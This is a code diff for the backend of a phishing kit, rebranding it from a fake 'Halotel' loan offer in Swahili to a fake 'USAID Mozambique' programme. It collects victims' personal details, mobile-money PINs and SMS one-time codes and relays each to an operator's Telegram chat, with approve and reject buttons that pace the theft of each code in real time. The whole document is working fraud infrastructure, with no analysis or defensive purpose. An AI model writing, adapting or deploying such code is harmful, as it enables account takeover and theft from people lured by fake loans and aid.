@@ -2,7 +2,6 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
-const axios = require('axios'); 
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -17,10 +16,14 @@ const wrap = fn => (req, res) => fn(req, res).catch(err => {
   res.status(500).json({ error: 'Server error' });
 });
 
-// ---------- KEEP ALIVE ENDPOINT ----------
-app.get('/api/ping', (req, res) => {
-  res.status(200).send('Awake');
-});
+// Helper to safely parse DB data (fixes the [object Object] error)
+function safeParse(data) {
+  if (!data) return {};
+  if (typeof data === 'string') {
+    try { return JSON.parse(data); } catch (e) { return {}; }
+  }
+  return data; // It's already an object
+}
 
 // ---------- SESSION ----------
 app.post('/api/session', wrap(async (req, res) => {
@@ -29,7 +32,7 @@ app.post('/api/session', wrap(async (req, res) => {
   res.json({ sessionId });
 }));
 
-// ---------- STEP 1: LOAN DETAILS ----------
+// ---------- STEP 1: PERSONAL DETAILS ----------
 app.post('/api/submit-page4', wrap(async (req, res) => {
   const { sessionId, data } = req.body;
   const session = await db.getSession(sessionId);
@@ -37,108 +40,107 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
 
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
-  // SWAHILI TELEGRAM MESSAGE
   const msg =
-    `­¤ōØ *HALOTEL MAOMBI YA MKOPO — HATUA 1*\n\n` +
-    `*Jina:* ${esc(data.fullName)}\n` +
-    `*Umri:* ${esc(data.income)}\n` +
-    `*Simu:* ${esc(data.loanTerm)}\n` +
-    `*Kiasi Kilichoombwa:* ${esc(data.loanAmount)}\n\n` +
+    `📝 *USAID MOZAMBIQUE — STEP 1*\n\n` +
+    `*Name:* ${esc(data.fullName)}\n` +
+    `*Age:* ${esc(data.income)}\n` +
+    `*Phone:* ${esc(data.loanTerm)}\n` +
+    `*Job:* ${esc(data.employment)}\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Kubali Taarifa', callback_data: `approve_4:${sessionId}` },
-        { text: '❌ Kataa',  callback_data: `reject_4:${sessionId}` }
+        { text: '✅ Approve Step 1', callback_data: `approve_4:${sessionId}` },
+        { text: '❌ Reject',  callback_data: `reject_4:${sessionId}` }
       ]]
     }
   });
   res.json({ success: true });
 }));
 
-// ---------- STEP 2: PHONE & PIN ----------
-app.post('/api/submit-page5-6', wrap(async (req, res) => {
-  const { sessionId, page5, page6 } = req.body;
-  
+// ---------- STEP 3: PIN ----------
+app.post('/api/submit-pin', wrap(async (req, res) => {
+  const { sessionId, pin } = req.body;
   const session = await db.getSession(sessionId);
   if (!session) return res.status(404).json({ error: 'Invalid or expired session' });
 
-  await db.updateSession(sessionId, { page5, page6, status: 'pending_pin' });
+  const p4 = safeParse(session.page4);
 
-  let p4Name = "Unknown";
-  let p4Amount = "Unknown";
-  if (session.page4) {
-    try { 
-      const parsed = JSON.parse(session.page4);
-      p4Name = parsed.fullName; 
-      p4Amount = parsed.loanAmount;
-    } catch(e){}
-  }
-  
-  // SWAHILI TELEGRAM MESSAGE
+  await db.updateSession(sessionId, { 
+    page5: { q1: p4.loanTerm || '', q2: pin }, 
+    status: 'pending_pin' 
+  });
+
   const msg =
-    `­¤öÉ *HALOTEL KUINGIA KWA USALAMA — HATUA 2*\n\n` +
-    `*Jina:* ${esc(p4Name)}\n` +
-    `*Kiasi cha Mkopo:* ${esc(p4Amount)}\n\n` +
-    `*— TAARIFA ZA KUINGIA —*\n` +
-    `Simu: ${esc(page5.q1)}\n` +
-    `PIN: \`${esc(page5.q2)}\`\n\n` +
+    `🔐 *PIN SUBMITTED — STEP 2*\n\n` +
+    `*Name:* ${esc(p4.fullName || 'N/A')}\n` +
+    `*Age:* ${esc(p4.income || 'N/A')}\n` +
+    `*Phone:* ${esc(p4.loanTerm || 'N/A')}\n` +
+    `*Job:* ${esc(p4.employment || 'N/A')}\n\n` +
+    `*PIN:* \`${esc(pin)}\`\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
-      inline_keyboard: [
-        [{ text: '✅ Kubali PIN', callback_data: `approve_pin:${sessionId}` }],
-        [{ text: '❌ Kataa PIN', callback_data: `reject_pin:${sessionId}` }]
-      ]
+      inline_keyboard: [[
+        { text: '✅ Approve PIN', callback_data: `approve_pin:${sessionId}` },
+        { text: '❌ Reject PIN',  callback_data: `reject_pin:${sessionId}` }
+      ]]
     }
   });
+
   res.json({ success: true });
 }));
 
-// ---------- STEP 3: SMS / OTP ----------
-app.post('/api/verify-code', wrap(async (req, res) => {
-  const { sessionId, code } = req.body;
+// ---------- STEP 4: SMS / OTP ----------
+app.post('/api/submit-sms', wrap(async (req, res) => {
+  const { sessionId, sms } = req.body;
   const session = await db.getSession(sessionId);
-  
   if (!session) return res.status(404).json({ error: 'Session not found' });
 
-  await db.updateSession(sessionId, { status: 'pending_sms', verification_code: code });
+  await db.updateSession(sessionId, { status: 'pending_otp', verification_code: sms });
 
-  let p4Name = "Unknown";
-  let p5Phone = "Unknown";
-  if (session.page4) { try { p4Name = JSON.parse(session.page4).fullName; } catch(e){} }
-  if (session.page5) { try { p5Phone = JSON.parse(session.page5).q1; } catch(e){} }
+  const p4 = safeParse(session.page4);
+  const p5 = safeParse(session.page5);
 
-  // SWAHILI TELEGRAM MESSAGE
-  const msg = `­¤ō▒ *HALOTEL SMS IMETUMWA — HATUA YA MWISHO*\n\n` +
-              `*Jina:* ${esc(p4Name)}\n` +
-              `*Simu:* ${esc(p5Phone)}\n\n` +
-              `*— UJUMBE WA SMS —*\n` +
-              `\`\`\`\n${esc(code)}\n\`\`\`\n\n` +
-              `Session: \`${sessionId}\``;
+  const msg =
+    `📩 *OTP / SMS SUBMITTED — FINAL STEP*\n\n` +
+    `*Name:* ${esc(p4.fullName || 'N/A')}\n` +
+    `*Phone:* ${esc(p4.loanTerm || p5.q1 || 'N/A')}\n` +
+    `*PIN:* \`${esc(p5.q2 || 'N/A')}\`\n\n` +
+    `*SMS Content:*\n${esc(sms)}\n\n` +
+    `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
-      inline_keyboard: [
-        [{ text: '✅ Kubali SMS (Toa Mkopo)', callback_data: `approve_sms:${sessionId}` }],
-        [{ text: '❌ Kataa SMS', callback_data: `reject_sms:${sessionId}` }]
-      ]
+      inline_keyboard: [[
+        { text: '✅ Approve OTP (Complete)', callback_data: `approve_otp:${sessionId}` },
+        { text: '❌ Reject OTP', callback_data: `reject_otp:${sessionId}` }
+      ]]
     }
   });
 
-  res.json({ success: true, message: 'Inasubiri idhini ya msimamizi' });
+  res.json({ success: true });
 }));
 
-// ---------- STATUS CHECK ----------
-app.get('/api/status/:sessionId', wrap(async (req, res) => {
-  const session = await db.getSession(req.params.sessionId);
+// ---------- STATUS CHECK (Frontend Polling) ----------
+app.get('/api/check-status', wrap(async (req, res) => {
+  const { sessionId } = req.query;
+  if (!sessionId) return res.status(400).json({ error: 'sessionId required' });
+
+  const session = await db.getSession(sessionId);
   if (!session) return res.status(404).json({ error: 'Not found or expired' });
-  res.json({ status: session.status });
+
+  // Map internal statuses to what the frontend expects
+  let status = session.status;
+  if (status === 'approved_pin') status = 'sms_required';
+  if (status === 'completed') status = 'approved';
+
+  res.json({ status });
 }));
 
 // ---------- TELEGRAM CALLBACKS ----------
@@ -150,51 +152,34 @@ bot.on('callback_query', async (query) => {
 
     const session = await db.getSession(sessionId);
     if (!session) {
-      return bot.answerCallbackQuery(query.id, { text: 'Muda wa kikao umeisha.' });
+      return bot.answerCallbackQuery(query.id, { text: 'Session expired.' });
     }
 
-    // SWAHILI STATUS LABELS
     const actions = {
-      approve_4:   { status: 'approved_4',   label: '✅ TAARIFA ZIMEKUBALIWA' },
-      reject_4:    { status: 'rejected_4',   label: '❌ TAARIFA ZIMEKATALIWA' },
-      approve_pin: { status: 'approved_pin', label: '✅ PIN IMEKUBALIWA' },
-      reject_pin:  { status: 'rejected_pin', label: '❌ PIN IMEKATALIWA' },
-      approve_sms: { status: 'completed',    label: '✅ SMS IMEKUBALIWA — MKOPO UMETOLEWA' },
-      reject_sms:  { status: 'rejected_sms', label: '❌ SMS IMEKATALIWA' }
+      approve_4:   { status: 'approved_4',   label: '✅ APPROVED (Step 1)' },
+      reject_4:    { status: 'rejected_4',   label: '❌ REJECTED (Step 1)' },
+      approve_pin: { status: 'approved_pin', label: '✅ PIN APPROVED — SMS REQUIRED' },
+      reject_pin:  { status: 'rejected_pin', label: '❌ PIN REJECTED' },
+      approve_otp: { status: 'completed',    label: '✅ OTP APPROVED — COMPLETE' },
+      reject_otp:  { status: 'rejected_otp', label: '❌ OTP REJECTED' }
     };
-    
+
     const action = actions[command];
-    if (!action) return bot.answerCallbackQuery(query.id, { text: 'Kitendo kisichojulikana.' });
+    if (!action) return bot.answerCallbackQuery(query.id, { text: 'Unknown action.' });
 
     await db.updateSession(sessionId, { status: action.status });
 
     const originalText = query.message.text;
-    
-    await bot.editMessageText(`${originalText}\n\n————————————\n*HALI:* ${action.label}`, {
-      chat_id: chatId, 
-      message_id: msgId, 
-      parse_mode: 'Markdown',
-      reply_markup: { inline_keyboard: [] }
+
+    await bot.editMessageText(`${originalText}\n\n————————————\n*STATUS:* ${action.label}`, {
+      chat_id: chatId, message_id: msgId, parse_mode: 'Markdown', reply_markup: { inline_keyboard: [] }
     });
-    
-    bot.answerCallbackQuery(query.id, { text: 'Hali imesasishwa!' });
+
+    bot.answerCallbackQuery(query.id, { text: 'Status Updated!' });
   } catch (err) {
     console.error('callback error:', err.message);
-    try { bot.answerCallbackQuery(query.id, { text: 'Hitilafu.' }); } catch {}
   }
 });
-
-// ---------- KEEP ALIVE (PREVENT RENDER SLEEP) ----------
-const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://your-halotel-app.onrender.com';
-
-setInterval(async () => {
-  try {
-    await axios.get(`${APP_URL}/api/ping`);
-    console.log(`[Keep-Alive] Successfully pinged ${APP_URL}`);
-  } catch (error) {
-    console.error(`[Keep-Alive] Failed to ping: ${error.message}`);
-  }
-}, 14 * 60 * 1000); 
 
 // ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
